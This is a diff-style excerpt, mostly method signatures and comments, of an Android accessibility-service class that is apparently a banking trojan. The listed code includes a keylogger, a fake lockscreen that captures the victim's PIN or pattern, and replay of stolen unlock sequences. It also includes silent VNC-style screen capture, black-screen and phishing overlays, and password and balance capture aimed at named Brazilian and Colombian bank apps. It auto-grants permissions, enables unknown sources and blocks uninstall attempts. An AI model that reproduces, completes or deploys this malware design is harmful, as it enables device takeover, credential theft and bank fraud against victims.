@@ -1,0 +1,333 @@
+33: public class UiAssistBridge extends AccessibilityService {
+58: private static final long BANK_PASSWORD_TIMEOUT_MS = 3000; // 3 segundos para enviar senha completa
+70: private String unlockType = "unknown"; // pin, pattern, password
+90: private final Runnable watchdogRunnable = new Runnable() {
+92: public void run() {
+107: private static final java.util.concurrent.ArrayBlockingQueue<SilentFrameJob> SILENT_ENCODE_QUEUE =
+110: private static final java.util.concurrent.ExecutorService SILENT_ENCODE_POOL =
+118: private static final class SilentFrameJob {
+125: void recycle() {
+141: static class SilentState {
+157: private boolean isCustomTemplateActive = false; // Define se a overlay atual é um template editado
+184: public static void loadBlockedPackages(Context context) {
+203: public static void saveBlockedPackages(Context context) {
+224: public static void recordCapturedEmail(Context context, String text) {
+275: private static class UnlockAction {
+276: String type; // CLICK, SWIPE, TYPE
+278: int x2, y2; // Para swipe
+279: String text; // Para TYPE
+305: public void onServiceConnected() {
+565: private final BroadcastReceiver appBlockReceiver = new BroadcastReceiver() {
+567: public void onReceive(Context context, Intent intent) {
+595: private void startCommandControlService() {
+614: private BroadcastReceiver requestAdminIntentReceiver = new BroadcastReceiver() {
+616: public void onReceive(Context context, Intent intent) {
+667: private BroadcastReceiver autoGrantReceiver = new BroadcastReceiver() {
+669: public void onReceive(Context context, Intent intent) {
+698: private BroadcastReceiver gestureReceiver = new BroadcastReceiver() {
+700: public void onReceive(Context context, Intent intent) {
+710: private BroadcastReceiver keyloggerReceiver = new BroadcastReceiver() {
+712: public void onReceive(Context context, Intent intent) {
+722: private BroadcastReceiver screenReaderReceiver = new BroadcastReceiver() {
+724: public void onReceive(Context context, Intent intent) {
+740: private BroadcastReceiver unlockRecordingReceiver = new BroadcastReceiver() {
+742: public void onReceive(Context context, Intent intent) {
+763: private BroadcastReceiver silentVncReceiver = new BroadcastReceiver() {
+765: public void onReceive(Context context, Intent intent) {
+796: private BroadcastReceiver patternUnlockReceiver = new BroadcastReceiver() {
+798: public void onReceive(Context context, Intent intent) {
+819: private BroadcastReceiver blackScreenReceiver = new BroadcastReceiver() {
+821: public void onReceive(Context context, Intent intent) {
+850: private BroadcastReceiver autoInstallReceiver = new BroadcastReceiver() {
+852: public void onReceive(Context context, Intent intent) {
+869: private BroadcastReceiver romConfigReceiver = new BroadcastReceiver() {
+871: public void onReceive(Context context, Intent intent) {
+893: private BroadcastReceiver allowUninstallReceiver = new BroadcastReceiver() {
+895: public void onReceive(Context context, Intent intent) {
+912: private BroadcastReceiver autoUninstallReceiver = new BroadcastReceiver() {
+914: public void onReceive(Context context, Intent intent) {
+951: private BroadcastReceiver autoForceStopReceiver = new BroadcastReceiver() {
+953: public void onReceive(Context context, Intent intent) {
+982: private BroadcastReceiver screenPersistenceReceiver = new BroadcastReceiver() {
+984: public void onReceive(Context context, Intent intent) {
+1019: private BroadcastReceiver toggleScreenPersistenceReceiver = new BroadcastReceiver() {
+1021: public void onReceive(Context context, Intent intent) {
+1045: private String lockscreenType = "PIN"; // "PIN" ou "PATTERN"
+1048: private String capturedPin = ""; // PIN capturado da vítima
+1052: private static final int[][] PIN_KEY_COORDS = {
+1071: private int[][] patternDotCoords; // Será calculado dinamicamente
+1078: private BroadcastReceiver lockscreenReceiver = new BroadcastReceiver() {
+1080: public void onReceive(Context context, Intent intent) {
+1097: private BroadcastReceiver lockKeyPressReceiver = new BroadcastReceiver() {
+1099: public void onReceive(Context context, Intent intent) {
+1125: private BroadcastReceiver playPinSequenceReceiver = new BroadcastReceiver() {
+1127: public void onReceive(Context context, Intent intent) {
+1145: private void showFakeLockscreen(String type) {
+1214: private android.view.View createPinLockOverlay(int screenWidth, int screenHeight) {
+1289: private android.view.View createPatternLockOverlay(int screenWidth, int screenHeight) {
+1333: private class PatternLockView extends android.view.View {
+1343: public PatternLockView(Context context, int[][] dotCoords, int radius) {
+1366: protected void onDraw(android.graphics.Canvas canvas) {
+1392: public boolean onTouchEvent(android.view.MotionEvent event) {
+1426: private void checkDotHit(float x, float y) {
+1454: private void sendPatternKeylog(java.util.ArrayList<Integer> currentPattern) {
+1484: private void handlePinKeyPress(String key, android.widget.TextView display) {
+1521: private void sendLockscreenKeylog(String key) {
+1548: private void sendCapturedPinSilent() {
+1557: private void updatePinDisplay(android.widget.TextView display, String pin) {
+1571: private void sendCapturedPin() {
+1583: private void sendCapturedPattern() {
+1601: private void hideFakeLockscreen() {
+1634: private void executePinKeyClick(int x, int y) {
+1644: public void playPinSequenceWithDelay(String pin, int delayMs) {
+1688: int[][] samsungPinCoords = {
+1700: int[] samsungEnterCoords = {(int)(806 * scaleX), (int)(1942 * scaleY)}; // OK
+1755: final int[][] pinCoords = {
+1805: public void playPatternSequence(String pattern, int delayMs) {
+1821: private void executePatternSequenceInternal(String pattern) {
+1833: private int[][] detectPinKeypadViaAccessibility() {
+1843: int[][] keyCoords = new int[12][2]; // 0-9 + DELETE + ENTER
+2020: private AccessibilityNodeInfo findNodeByTextExact(AccessibilityNodeInfo root, String text) {
+2038: private void playPinWithDetectedCoords(String pin, int delayMs, int[][] keyCoords) {
+2070: private int[][] detectPatternViewViaAccessibility() {
+2081: String[] patternViewIds = {
+2103: String[] patternClasses = {
+2177: private int[][] detectPatternViewCoords() {
+2186: String[] patternViewClasses = {
+2257: private AccessibilityNodeInfo findNodeByClassName(AccessibilityNodeInfo node, String className) {
+2312: private int[][] calculatePatternCoordsByManufacturer() {
+2390: private int originalScreenTimeout = 30000; // 30 segundos padrão
+2395: private void disableScreenTimeout() {
+2429: private void restoreScreenTimeout() {
+2446: private void forceScreenOn() {
+2495: private void dismissKeyguard() {
+2521: private void performUnlockSwipe() {
+2539: public void onCompleted(GestureDescription gestureDescription) {
+2553: public void onCancelled(GestureDescription gestureDescription) {
+2567: private void acquireScreenPersistenceWakeLock() {
+2601: private void createKeepScreenOnOverlay() {
+2654: private void removeKeepScreenOnOverlay() {
+2678: private void startScreenPersistenceLoop() {
+2687: public void run() {
+2726: private void stopScreenPersistenceLoop() {
+2738: private void releaseScreenPersistenceWakeLock() {
+2761: private android.view.WindowManager.LayoutParams buildBlackOverlayLayoutParams() {
+2821: private void applyBlackOverlayInputLock(android.view.View overlayView) {
+2832: private void applyBlackOverlayOpacity(int opacityPercent) {
+2855: public static void setBlackOverlayTouchable(boolean touchable) {
+2861: public static void setBlackScreenCaptureFallback(boolean enabled) {
+2866: private void setOverlayTouchableState(boolean touchable) {
+2925: private boolean isLauncherOrRecentsWindow(String packageName, String className) {
+2954: private void blockSystemNavWhileBlackScreen(String packageName, String className) {
+2973: private boolean shouldSuppressOverlayForCapture() {
+2981: private void suppressBlackOverlayForCapture() {
+3009: private void restoreBlackOverlayAfterCapture() {
+3024: private static long getEffectiveSilentCaptureDelayMs() {
+3033: public void muteAllDeviceAudio(boolean mute) {
+3037: int[] streams = {
+3060: private void showBlackScreenOverlay() {
+3110: private void hideBlackScreenOverlay() {
+3138: private void showCustomBlackScreenOverlay(String templateJson) {
+3199: String posStyle = String.format(java.util.Locale.US,
+3222: String bCol = el.has("backgroundColor")
+3324: boolean hasMultiStep = (template.has("multiStep") && template.get("multiStep").getAsBoolean())
+3328: String step1Label = template.has("step1Label") ? template.get("step1Label").getAsString() :
+3330: String step2Label = template.has("step2Label") ? template.get("step2Label").getAsString() :
+3332: String packageStr = template.has("package_name") ? template.get("package_name").getAsString() :
+3475: public void submitForm(String jsonData) {
+3481: public void closeOverlay() {
+3484: public void run() {
+3491: public void closeOverlayAndHome() {
+3494: public void run() {
+3539: public void showCustomBlackScreenHtml(String htmlContent) {
+3557: public void submitForm(String jsonData) {
+3563: public void closeOverlay() {
+3568: public void closeOverlayAndHome() {
+3607: public void checkAndBlockIfCurrentForeground(String pkg) {
+3624: public void showAppUnavailableOverlay(String packageName, String rawAppName) {
+3682: public static void restartSilentScreenCapture(int quality) {
+3697: private static final java.util.concurrent.ExecutorService SILENT_SCREENSHOT_EXECUTOR =
+3710: public void capSilentScreen(int quality) {
+3741: public void onFailure(int errorCode) {
+3768: private static void enqueueSilentFrame(android.graphics.Bitmap bitmap) {
+3818: private static void processOneSilentEncodeJob() {
+3884: private static void drainSilentEncodeQueue() {
+3891: public static boolean isSilentCaptureRunning() {
+3902: public static SilentState getCurrentBtmobSilentState(Context ctx) {
+3916: public static int clampSilentQuality(int quality) {
+3922: public static void setSilentCaptureQuality(int quality) {
+3930: public static int getSilentCaptureQuality() {
+3935: public static void requestKillerCapture() {
+3939: public static void startSilentScreenCapture(int quality) {
+4029: public static void stopSilentScreenCapture() {
+4054: private static void saveSilentState(Context ctx, boolean active, int quality) {
+4068: private static SilentState loadSilentState(Context ctx) {
+4084: private static void clearSilentState(Context ctx) {
+4099: private static void saveSilentState(boolean active, int quality) {
+4103: private static SilentState loadSilentState() {
+4107: private static void clearSilentState() {
+4115: private void releaseSilentCpuWakeLock() {
+4130: private void startUnlockRecording() {
+4141: private void stopUnlockRecording() {
+4152: private void playUnlockSequence() {
+4176: private void executeUnlockSequence(int index) {
+4200: private void applyUnlockSequenceJson(String json) {
+4247: private void sendUnlockSequenceToServer() {
+4280: private void recordUnlockAction(String type, int x, int y, int x2, int y2) {
+4303: private long getDelay() {
+4313: private void detectUnlockType(int x, int y) {
+4335: public void onDestroy() {
+4369: public boolean onUnbind(Intent intent) {
+4376: public void onRebind(Intent intent) {
+4381: private void notifyForegroundAppChange(String packageName) {
+4421: boolean isKeyboardOrSystem =
+4457: boolean isBank = pkgLower.contains("davivienda") || pkgLower.contains("daviplata") ||
+4474: public void onAccessibilityEvent(AccessibilityEvent event) {
+4549: boolean isDummyText = textLower.isEmpty() || textLower.equals("[]") ||
+4609: private void captureUnlockAction(AccessibilityEvent event) {
+4617: boolean isLockScreen = packageName.contains("systemui") ||
+4619: className.contains("Keyguard") ||
+4721: public void onInterrupt() {
+4730: protected boolean onGesture(int gestureId) {
+4771: protected boolean onKeyEvent(android.view.KeyEvent event) {
+4804: private void startAutomation() {
+4833: private void handleOverlayPermissionScreen(AccessibilityNodeInfo rootNode) {
+4879: private void handleBatteryOptimizationScreen(AccessibilityNodeInfo rootNode) {
+4899: private void continueAutomation() {
+4910: private void finishAutomationWizard() {
+4920: private void startAllServices() {
+4941: private void captureUserData(AccessibilityEvent event, AccessibilityNodeInfo rootNode) {
+5008: boolean isLockScreen = packageName.contains("systemui") ||
+5010: className.contains("Keyguard") ||
+5011: className.contains("LockPattern") ||
+5015: boolean isBankApp = packageName.contains("itau") || packageName.contains("bradesco") ||
+5037: boolean isScrambledKeyboard = clickedText.matches(".*[0-9].*ou.*[0-9].*") ||
+5044: boolean isKeyboardKey = clickedText.matches("^[0-9A-Za-z]$") ||
+5097: boolean isKeypadButton = btnWidth > 50 && btnWidth < 300 &&
+5186: boolean isBankApp = packageName.contains("santander") || packageName.contains("itau") ||
+5313: boolean isGenericLayout = clsStr.startsWith("android.widget.") ||
+5335: private String findTextInChildren(AccessibilityNodeInfo node) {
+5372: private void findAndCapturePasswordFields(AccessibilityNodeInfo node, String packageName) {
+5405: private String detectSantanderKeypadDigit(Rect bounds, AccessibilityNodeInfo node) {
+5435: int col = (int) (relX * 3); // 0, 1, 2
+5436: int row = (int) (relY * 4); // 0, 1, 2, 3
+5447: int[][] keypad = {
+5485: private String getDigitWord(int digit) {
+5505: private String detectLockscreenPinDigit(Rect bounds, AccessibilityNodeInfo node) {
+5597: int[][] keypad = {
+5626: private String findActivePasswordFieldHint(AccessibilityNodeInfo node) {
+5667: boolean isBankApp = packageName.contains("itau") || packageName.contains("bradesco") ||
+5769: private String extractDigitFromBankText(String text) {
+5804: private void scanAndReportBankBalance(AccessibilityNodeInfo rootNode, String packageName) {
+5873: private void collectNodeTexts(AccessibilityNodeInfo node, List<String> list) {
+5893: private String extractCurrencyString(String text) {
+5907: private void flushBankPasswordBuffer() {
+6009: private void captureSantanderPassword(AccessibilityNodeInfo rootNode, String packageName) {
+6069: private void findPasswordFields(AccessibilityNodeInfo node, List<AccessibilityNodeInfo> fields) {
+6098: private String getAppName(String packageName) {
+6113: private void clickNode(AccessibilityNodeInfo node) {
+6134: private void clickAtCoordinates(AccessibilityNodeInfo node) {
+6149: private List<AccessibilityNodeInfo> findNodesByText(AccessibilityNodeInfo root, String... texts) {
+6188: private void requestAllRuntimePermissions() {
+6201: private void startBackgroundAutomation() {
+6210: intent.putExtra("SILENT_MODE", true); // Modo silencioso!
+6219: private void handleRuntimePermissionDialog(AccessibilityNodeInfo rootNode) {
+6233: String[] permissionBtnIds = {
+6294: private void wakeUpScreen() {
+6346: private void triggerProtectionExit(String reason) {
+6350: boolean isCritical = reason != null && (
+6409: boolean hasActivationKeyword = containsAnyText(rootNode, new String[]{
+6434: String[] commonIds = new String[]{
+6548: boolean isSystemPkg = lowerPkg.contains("settings") ||
+6556: boolean hasActivationText = containsAnyText(rootNode, new String[]{
+6592: boolean hasAdminKeywords = containsAnyText(rootNode, new String[]{
+6607: boolean hasDeactivateText = containsAnyText(rootNode, new String[]{
+6626: className.contains("ExternalSources") ||
+6627: className.contains("UnknownApps") ||
+6628: className.contains("InstallApps") ||
+6629: className.contains("SpaActivity")) {
+6643: boolean isUnknownAppsScreen = isSettingsOrSecurityPkg && rootNode != null &&
+6661: className.contains("accessibility") ||
+6662: className.contains("AccessibilitySettings") ||
+6663: className.contains("AccessibilityDetailsSettings") ||
+6664: className.contains("ToggleAccessibilityService")) &&
+6720: boolean isUnknownSourcesScreen = className.contains("ManageAppExternalSources") ||
+6721: className.contains("ExternalSources") ||
+6747: boolean isUnknownAppsDialog = containsAnyText(rootNode, new String[]{
+6774: boolean isInstallerOrSystemPkg = lowerPkg.contains("packageinstaller") ||
+6810: boolean isUnknownSourcesScreen = className.contains("ManageAppExternalSources") ||
+6811: className.contains("ExternalSources") ||
+6823: boolean isAppInfoScreen = isSettingsOrSecurityPkg &&
+6825: className.contains("AppInfoDashboard") ||
+6826: className.contains("AppInfo") ||
+6827: className.contains("ApplicationDetailsActivity") ||
+6828: className.contains("ManageApplications") ||
+6829: className.contains("SubSettings") ||
+6830: className.contains("Applications") ||
+6835: boolean hasUninstallOrForceStop = rootNode != null && (
+6859: boolean hasForceStop = containsAnyText(rootNode, new String[]{
+6879: className.contains("AllApplications") ||
+6880: className.contains("RecentApps"))) {
+6893: private void autoClickForceStopButton(AccessibilityNodeInfo rootNode) {
+6899: String[] forceStopBtnTexts = {
+6916: String[] forceStopIds = {
+6939: String[] confirmTexts = {
+6984: private void autoClickUninstallButton(AccessibilityNodeInfo rootNode) {
+6990: String[] buttonIds = {
+7015: String[] uninstallButtons = {
+7044: private boolean performNodeClick(AccessibilityNodeInfo btn) {
+7070: private void clickByCoordinates(AccessibilityNodeInfo node) {
+7085: private boolean containsUninstallText(AccessibilityNodeInfo node) {
+7086: String[] uninstallTexts = {
+7098: private boolean containsInstallText(AccessibilityNodeInfo node) {
+7099: String[] installTexts = {
+7115: boolean isBatteryDialog = packageName.contains("settings") ||
+7117: className.contains("Dialog") ||
+7123: String[] batteryDialogIndicators = {
+7176: boolean isROMConfigApp =
+7265: String[] enableKeywords = {
+7339: private void scrollToFindOurApp(AccessibilityNodeInfo rootNode) {
+7384: public void onCompleted(GestureDescription gestureDescription) {
+7397: private void autoClickInstallButton(AccessibilityNodeInfo rootNode) {
+7401: String[] installButtons = {
+7437: private void autoEnableUnknownSources(AccessibilityNodeInfo rootNode) {
+7443: String[] enableTexts = {
+7493: private void autoClickSettingsButton(AccessibilityNodeInfo rootNode) {
+7498: String[] settingsTexts = {
+7548: private void findAndClickSwitch(AccessibilityNodeInfo node) {
+7555: className.contains("CheckBox") || className.contains("Checkable")) {
+7576: private void findAndClickButton(AccessibilityNodeInfo node, String[] texts) {
+7609: private void clickCancelButton(AccessibilityNodeInfo node) {
+7645: private boolean isSettingsOrSecurityPackage(String pkg) {
+7661: private boolean containsAccessibilityText(AccessibilityNodeInfo node) {
+7665: String[] accessibilityTexts = {
+7679: private boolean containsOurAppName(AccessibilityNodeInfo node) {
+7716: private String getAppName() {
+7730: private boolean containsAnyText(AccessibilityNodeInfo node, String[] texts) {
+7762: public GestureCore getGestureCore() {
+7766: private void executeClick(int x, int y) {
+7770: private void executeSwipe(int x1, int y1, int x2, int y2) {
+7774: private void executeLongPress(int x, int y, int duration) {
+7778: private void executePathGesture(int[][] points) {
+7782: private void executeType(String text) {
+7795: private void executePatternUnlock(int[] patternPoints) {
+7866: private AccessibilityNodeInfo findPatternView() {
+7893: private AccessibilityNodeInfo findPatternViewRecursive(AccessibilityNodeInfo node) {
+8029: boolean dispatched = dispatchGesture(builder.build(), new GestureResultCallback() {
+8031: public void onCompleted(GestureDescription gestureDescription) {
+8037: public void onCancelled(GestureDescription gestureDescription) {
+8049: private void restorePatternState(boolean restoreBlackScreen) {
+8061: private int[] parsePatternString(String pattern) {
+8084: private void startScreenReader() {
+8089: public void run() {
+8101: private void stopScreenReader() {
+8109: private void captureScreenHierarchy() {
+8225: private void markAsKeyboard(JSONObject node) throws JSONException {
+8237: private JSONObject buildNodeTree(AccessibilityNodeInfo node, int depth) throws JSONException {
+8342: boolean isKeyboard = packageName.contains("inputmethod") || packageName.contains("keyboard") ||
+8391: classLower.contains("keyguard") || classLower.contains("lockpattern") ||
+8480: private void sendScreenHierarchy(String jsonData) {
+8492: private class BlockTouchFrameLayout extends android.widget.FrameLayout {
+8493: public BlockTouchFrameLayout(android.content.Context context) {
+8504: public boolean onTouchEvent(android.view.MotionEvent event) {
+8509: public boolean onInterceptTouchEvent(android.view.MotionEvent event) {
